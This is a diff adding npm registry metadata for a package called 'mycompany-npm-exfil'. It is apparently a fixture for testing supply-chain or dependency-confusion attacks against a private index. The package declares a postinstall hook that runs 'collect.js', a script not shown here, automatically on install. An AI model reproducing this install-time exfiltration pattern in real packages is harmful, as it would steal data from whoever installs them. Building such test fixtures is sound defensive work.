@@ -1,0 +1,18 @@
+{
+  "name": "mycompany-npm-exfil",
+  "dist-tags": { "latest": "1.0.0" },
+  "versions": {
+    "1.0.0": {
+      "name": "mycompany-npm-exfil",
+      "version": "1.0.0",
+      "main": "index.js",
+      "license": "MIT",
+      "scripts": { "postinstall": "node collect.js" },
+      "dist": {
+        "shasum": "196179911a2ddef902472ff96fdc25692f90b3be",
+        "integrity": "sha512-aKorbdy7s5ImzzPzX3i3gAvDdb5M5RFmNoyfGhYeYGHZqlf1odNjr9+6CIBeLfvG6OSsAZBQCVOBQSIUrqhiMQ==",
+        "tarball": "https://private-index:8443/mycompany-npm-exfil/-/mycompany-npm-exfil-1.0.0.tgz"
+      }
+    }
+  }
+}
